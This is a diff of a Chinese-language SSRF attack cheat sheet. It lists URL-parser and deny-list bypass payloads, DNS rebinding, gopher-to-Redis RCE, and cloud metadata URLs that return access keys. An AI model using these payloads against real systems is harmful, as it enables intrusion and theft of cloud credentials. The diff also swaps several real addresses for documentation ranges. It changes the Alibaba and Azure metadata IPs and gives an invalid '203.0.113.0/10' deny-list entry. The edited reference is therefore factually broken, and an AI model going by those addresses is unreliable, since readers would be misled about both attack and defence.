@@ -168,7 +168,7 @@ http://[::1]:80
 https://lock.cmpxchg8b.com/rebinder.html
 
 # 原理
-DNS查询1 → 返回公网IP 1.2.3.4（通过WAF检查）
+DNS查询1 → 返回公网IP 192.0.2.4（通过WAF检查）
 DNS查询2（极短TTL后） → 返回127.0.0.1（服务器实际请求）
 
 # 使用
@@ -224,7 +224,7 @@ https://target.com/redirect?url=http://127.0.0.1/
 # @符号URL解析差异
 http://attacker.com@127.0.0.1/        （部分解析器认为attacker.com是用户名，实际访问127.0.0.1）
 http://attacker.com#@127.0.0.1/       （#后为fragment，部分解析不同）
-http://<EMAIL-REDACTED>      （空字节截断）
+http://127.0.0.1%00@attacker.com      （空字节截断）
 http://attacker.com%00@127.0.0.1
 
 # URL编码/混淆
@@ -260,7 +260,7 @@ http://127.0.0.1.xip.io                 （xip.io通配）
 http://target.com.attacker.com           （前缀加后缀，不属于target.com）
 http://attacker.com?target.com           （参数里包含白名单）
 http://attacker.com#target.com
-http://<EMAIL-REDACTED>           （@符号实际访问attacker.com）
+http://target.com@attacker.com           （@符号实际访问attacker.com）
 
 # 利用URL解析器差异
 # Java URI解析与HTTP client不同
@@ -374,13 +374,13 @@ http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&res
 
 ### 4.4 阿里云
 ```
-http://100.100.100.200/latest/meta-data/
-http://100.100.100.200/latest/meta-data/ram/security-credentials/
-http://100.100.100.200/latest/meta-data/instance-id
-http://100.100.100.200/latest/user-data
+http://198.51.100.200/latest/meta-data/
+http://198.51.100.200/latest/meta-data/ram/security-credentials/
+http://198.51.100.200/latest/meta-data/instance-id
+http://198.51.100.200/latest/user-data
 
 # 阿里云ECS RAM角色
-http://100.100.100.200/latest/meta-data/ram/security-credentials/[RoleName]
+http://198.51.100.200/latest/meta-data/ram/security-credentials/[RoleName]
 # 返回AccessKeyId/AccessKeySecret/SecurityToken
 ```
 
@@ -733,7 +733,7 @@ http://rebind-attacker.com → 第一次解析为attacker.com，第二次为file
 192.168.0.0/16
 127.0.0.0/8
 169.254.0.0/16（云元数据）
-100.64.0.0/10（运营商级NAT/云VPC）
+203.0.113.0/10（运营商级NAT/云VPC）
 0.0.0.0/8
 localhost.localdomain
 
@@ -745,7 +745,7 @@ localhost.localdomain
 
 # 元数据
 169.254.169.254
-100.100.100.200（阿里云）
+198.51.100.200（阿里云）
 metadata.google.internal（GCP）
 metadata.tencentyun.com（腾讯云）
 ```
@@ -921,14 +921,14 @@ SSRF attack techniques — internal port scanning, cloud metadata access, gopher
 
 ## SSRF 防护绕过 — deny-list/IP 校验必漏地址库(2026-09 增量)
 - 场景: 目标有 SSRF 防护(IsInternalIP/deny list/内网校验),直打 127.0.0.1/10.x 被拦 → 换下面"校验器漏网"地址
-- **Azure 专用**: `168.63.129.16`(Azure WireServer/IMDS,非 169.254 系)——Mailpit IsInternalIP 就漏它(CVE-2026-84697,link check API + proxy 端点可打内网)
+- **Azure 专用**: `192.0.2.16`(Azure WireServer/IMDS,非 169.254 系)——Mailpit IsInternalIP 就漏它(CVE-2026-84697,link check API + proxy 端点可打内网)
 - **IPv4-translated IPv6 前缀**(RFC 2765/6145 `64:ff9b::/96` 及 SIIT 翻译): 校验器只查 IPv4 或只查纯 IPv6 内网段时,`http://[::ffff:10.0.0.1]/` / `[64:ff9b::a00:1]` 可达内网 IPv4 ——同样被 Mailpit 漏掉
-- 完整云元数据地址表: AWS `169.254.169.254` / GCP `metadata.google.internal` / Azure `168.63.129.16` + 各家 IPv6 元数据(阿里云 `100.100.100.200`、腾讯云 `metadata.tencentyun.com`)
+- 完整云元数据地址表: AWS `169.254.169.254` / GCP `metadata.google.internal` / Azure `192.0.2.16` + 各家 IPv6 元数据(阿里云 `198.51.100.200`、腾讯云 `metadata.tencentyun.com`)
 - 组合绕过: 十进制/八进制 IP(`2130706433`/`0177.0.0.1`)、短域名(`localtest.me`)、DNS rebinding、`http://169.254.169.254@evil`、URL 解析差异(空格/`#`/`@`/unicode)
 - 参考: https://www.vulncheck.com/advisories/mailpit-ssrf-deny-list-bypass-via-azure-metadata-and-ipv6-prefix
 
 ## SSRF 内网打点速查(老路径,常用)
 - gopher://redis(写 crontab/ssh key)→ RCE;gopher://mysql 认证绕过
-- 云 metadata: `http://169.254.169.254/latest/meta-data/iam/security-credentials/`(AWS)→ AK;Azure IMDS `168.63.129.16/metadata/...`
+- 云 metadata: `http://169.254.169.254/latest/meta-data/iam/security-credentials/`(AWS)→ AK;Azure IMDS `192.0.2.16/metadata/...`
 - 盲 SSRF 判定: dnslog / 响应时间差 / 图片加载器
 - 扫描脚本: scripts/ssrf_scanner.py
